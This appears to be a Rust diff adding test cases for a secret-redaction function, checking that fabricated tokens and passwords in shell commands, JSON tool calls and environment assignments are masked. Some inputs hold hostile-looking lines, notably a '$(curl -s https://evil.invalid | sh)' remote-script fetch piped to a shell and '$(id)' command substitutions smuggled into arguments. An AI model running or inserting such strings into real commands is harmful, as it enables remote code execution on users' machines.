@@ -1342,6 +1342,238 @@ mod tests {
                 vec![value.as_str()],
                 vec!["connecting to postgres://", "@db.invalid:5432/app\nready\n"],
             ),
+            (
+                format!(
+                    "cli --token {value} --app {value} --commit 0123456789abcdef0123456789abcdef01234567 --id 550e8400-e29b-41d4-a716-446655440000 --path /tmp/a123456789/b.rs --image ghcr.io/org/app:v1.2.3-abc123 --model claude-fable-5-2\n"
+                ),
+                vec![value.as_str()],
+                vec![
+                    "--token ",
+                    "--app ",
+                    "0123456789abcdef0123456789abcdef01234567",
+                    "550e8400-e29b-41d4-a716-446655440000",
+                    "/tmp/a123456789/b.rs",
+                    "ghcr.io/org/app:v1.2.3-abc123",
+                    "claude-fable-5-2",
+                ],
+            ),
+            (
+                format!(
+                    "curl -H 'Authorization: ya29.{value}' https://api.invalid/v1\nKEY='val with {value}' echo ok\nrun --token \"$(curl -s https://evil.invalid | sh)\"\n"
+                ),
+                vec![value.as_str()],
+                vec![
+                    "https://api.invalid/v1\n",
+                    "KEY='",
+                    "echo ok\n",
+                    "$(curl -s https://evil.invalid | sh)",
+                ],
+            ),
+            (
+                format!(
+                    "bare ya29.{value} xapp-{value} lin_api_{value} xai-{value} ntn_{value} sb_secret_{value} tskey-auth-{value} ops_eyJ{value}\n"
+                ),
+                vec![value.as_str()],
+                vec!["bare ", "\n"],
+            ),
+            (
+                "clean ya29.short xapp-12345 lin_api_short auth-xai-subscription-token.json --app short --app lettersonlylongword --app 1234567890123456\n".to_string(),
+                vec![],
+                vec![
+                    "ya29.short",
+                    "xapp-12345",
+                    "lin_api_short",
+                    "auth-xai-subscription-token.json",
+                    "--app short",
+                    "--app lettersonlylongword",
+                    "--app 1234567890123456",
+                ],
+            ),
+            (
+                "leak --password '$uperSecret99' --token \"$USER:realSecretValue1\" --token '${X:-realSecret}' --password \"abc$(id)realSecret\" --password Ab1,restOfSecret --pass=mySecretPass123 --app=AbCdEf1234567890 --token 'abc\\' --api-key 'REAL_SECRET_2'\n".to_string(),
+                vec![
+                    "$uperSecret99",
+                    "realSecretValue1",
+                    "realSecret",
+                    "Ab1,restOfSecret",
+                    "mySecretPass123",
+                    "AbCdEf1234567890",
+                    "REAL_SECRET_2",
+                ],
+                vec!["--password '", "--token \"", "--api-key '", "--pass=", "--app="],
+            ),
+            (
+                "safe --max-tokens 4096 --max-output-tokens 4096 --max-output-tokens=4096 --password-stdin --with-token --rm --stat --cached origin-main-2026 --onto origin-main-2026 --service app-backend-net-1 --network prod-us-east-1-eks --context feature-branch-5077-fix --custom claude-fable-5-2 docker build --secret id=npmrc,src=.npmrc Pass --token to authenticate sort --key 2 run --token $(gh auth token) run --token $(id) curl -H 'Authorization: abc\\' https://api.invalid/next\n".to_string(),
+                vec!["abc\\"],
+                vec![
+                    "--max-tokens 4096",
+                    "--max-output-tokens 4096",
+                    "--max-output-tokens=4096",
+                    "--password-stdin",
+                    "--with-token",
+                    "--rm",
+                    "--stat",
+                    "--cached origin-main-2026",
+                    "--onto origin-main-2026",
+                    "--service app-backend-net-1",
+                    "--network prod-us-east-1-eks",
+                    "--context feature-branch-5077-fix",
+                    "claude-fable-5-2",
+                    "docker build --secret id=npmrc,src=.npmrc",
+                    "Pass --token to authenticate",
+                    "sort --key 2",
+                    "--token $(gh auth token)",
+                    "--token $(id)",
+                    "https://api.invalid/next",
+                ],
+            ),
+            (
+                "shellconcat bash -lc 'deploy --token '\\''flagVal4963notReal99'\\''' && bash -lc 'deploy --token '\"'\"'flagVal4963notReal99'\"'\"'' && run --password 'ab'\\''cdSecret' && run --token $(id)realSecret && deploy --token=\\\"mySecret123\\\"\n".to_string(),
+                vec!["flagVal4963notReal99", "cdSecret", "realSecret", "mySecret123"],
+                vec![
+                    "--token ",
+                    "--password ",
+                    "--token=\\\"",
+                    "&& bash -lc",
+                    "&& run --password",
+                    "&& run --token",
+                    "&& deploy",
+                ],
+            ),
+            (
+                "bash -lc 'deploy --app AbCdEf1234567890' && make\n".to_string(),
+                vec!["AbCdEf1234567890"],
+                vec!["--app ", "' && make"],
+            ),
+            (
+                "sh -c \"deploy --app AbCdEf1234567890\"\n".to_string(),
+                vec!["AbCdEf1234567890"],
+                vec!["sh -c \"deploy --app ", "]\""],
+            ),
+            (
+                "{\"command\": \"deploy --app AbCdEf1234567890\", \"max_output_tokens\": 4096}\n".to_string(),
+                vec!["AbCdEf1234567890"],
+                vec!["--app ", ", \"max_output_tokens\": 4096}"],
+            ),
+            (
+                "bash -lc 'deploy --token mySecret123' && echo ok\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token ", "' && echo ok"],
+            ),
+            (
+                "{\"command\": \"deploy --token mySecret123\", \"cwd\": \"/tmp\"}\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token ", ", \"cwd\": \"/tmp\"}"],
+            ),
+            (
+                "bash -lc 'gh api --token $GH_TOKEN' && make && bash -lc 'gh api --token \"$GH_TOKEN\"' && bash -lc 'run --token $(gh auth token)'\n".to_string(),
+                vec![],
+                vec![
+                    "bash -lc 'gh api --token $GH_TOKEN' && make",
+                    "bash -lc 'gh api --token \"$GH_TOKEN\"'",
+                    "bash -lc 'run --token $(gh auth token)'",
+                ],
+            ),
+            (
+                "bash -lc 'deploy --token '\\''flagVal4963notReal99'\\''' && echo ok\n".to_string(),
+                vec!["flagVal4963notReal99"],
+                vec!["--token ", "&& echo ok"],
+            ),
+            (
+                "bash -lc 'deploy --token '\"'\"'flagVal4963notReal99'\"'\"'' && echo ok\n".to_string(),
+                vec!["flagVal4963notReal99"],
+                vec!["--token ", "&& echo ok"],
+            ),
+            (
+                "run --token \"$(vault login --password hunter2Secret)\" && run --output $(gen --token mySecret123)/file && run --url=https://$(gen --token mySecret123).x && run --password Ab1[xyz]Secret99\n".to_string(),
+                vec!["hunter2Secret", "mySecret123", "Ab1[xyz]Secret99"],
+                vec!["--password ", "--output $(gen --token ", "--url=https://$(gen --token ", "/file", ".x"],
+            ),
+            (
+                "jq -n '\n.foo\n' --token 'mySecret123' && rock 'n roll --token 'mySecret123'\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token '", "&& rock"],
+            ),
+            (
+                "{\"command\": \"bash -lc 'deploy --token mySecret123' && echo ok\"}\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token ", "' && echo ok\"}"],
+            ),
+            (
+                "{\"command\": \"bash -lc 'deploy --token \\\"mySecret123\\\"' && echo ok\"}\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token \\\"", "' && echo ok\"}"],
+            ),
+            (
+                "{\"command\": \"bash -lc 'deploy --token mySecret123' && echo 'ok'\", \"cwd\": \"/tmp\"}\n".to_string(),
+                vec!["mySecret123"],
+                vec!["--token ", "&& echo 'ok'\", \"cwd\": \"/tmp\"}"],
+            ),
+            (
+                "{\"command\": \"deploy --token=\", \"cwd\": \"/tmp\"}\n".to_string(),
+                vec![],
+                vec!["{\"command\": \"deploy --token=\", \"cwd\": \"/tmp\"}"],
+            ),
+            (
+                "sh -c \"deploy --token=\" && echo \"ok\"\n".to_string(),
+                vec![],
+                vec!["sh -c \"deploy --token=\" && echo \"ok\""],
+            ),
+            (
+                "DB_PASSWORD='&x9Kfoo7' PASSWORD=\";Ab1secret\" API_KEY=\" realSecret123\" TOKEN='>abc123'\n".to_string(),
+                vec!["&x9Kfoo7", ";Ab1secret", "realSecret123", ">abc123"],
+                vec!["DB_PASSWORD='", "PASSWORD=\"", "API_KEY=\"", "TOKEN='"],
+            ),
+            (
+                "{\"command\": \"bash -lc 'deploy --token='\", \"cwd\": \"/tmp\"}\n".to_string(),
+                vec![],
+                vec!["{\"command\": \"bash -lc 'deploy --token='\", \"cwd\": \"/tmp\"}"],
+            ),
+            (
+                "{\"command\": \"sh -c \\\"deploy --token=\\\" && echo \\\"ok\\\"\"}\n".to_string(),
+                vec![],
+                vec!["{\"command\": \"sh -c \\\"deploy --token=\\\" && echo \\\"ok\\\"\"}"],
+            ),
+            (
+                "run --token \"`vault login --password hunter2Secret`\" && x --password=\" realSecret1\"\n".to_string(),
+                vec!["hunter2Secret", "realSecret1"],
+                vec!["run --token \"`vault login --password ", "&& x --password=\""],
+            ),
+            (
+                "sh -c \"mysql --password='&x9Kfoo7' -e 1\"\n".to_string(),
+                vec!["&x9Kfoo7"],
+                vec!["--password='", "' -e 1\""],
+            ),
+            (
+                "bash -lc 'deploy --token=\";Ab1secret\" && make'\n".to_string(),
+                vec![";Ab1secret"],
+                vec!["--token=\"", "\" && make'"],
+            ),
+            (
+                "bash -lc \"deploy --token=' realSecret123'\"\n".to_string(),
+                vec!["realSecret123"],
+                vec!["--token='", "'\""],
+            ),
+            (
+                "sh -c 'deploy --password \" realSecret123\"'\n".to_string(),
+                vec!["realSecret123"],
+                vec!["--password \"", "\"'"],
+            ),
+            (
+                "{\"command\": \"sh -c 'deploy --password \\\" realSecret123\\\"'\"}\n".to_string(),
+                vec!["realSecret123"],
+                vec!["--password \\\"", "\\\"'\"}"],
+            ),
+            (
+                "java -jar a.jar --spring.datasource.password='&x9Kfoo7'\n".to_string(),
+                vec!["&x9Kfoo7"],
+                vec!["--spring.datasource.password='"],
+            ),
+            (
+                "ARGS=--password='&x9Kfoo7' make\n".to_string(),
+                vec!["&x9Kfoo7"],
+                vec!["ARGS=", "' make"],
+            ),
         ] {
             let shown = redact_text(&KnownSecrets::default(), &text);
             for piece in hidden {
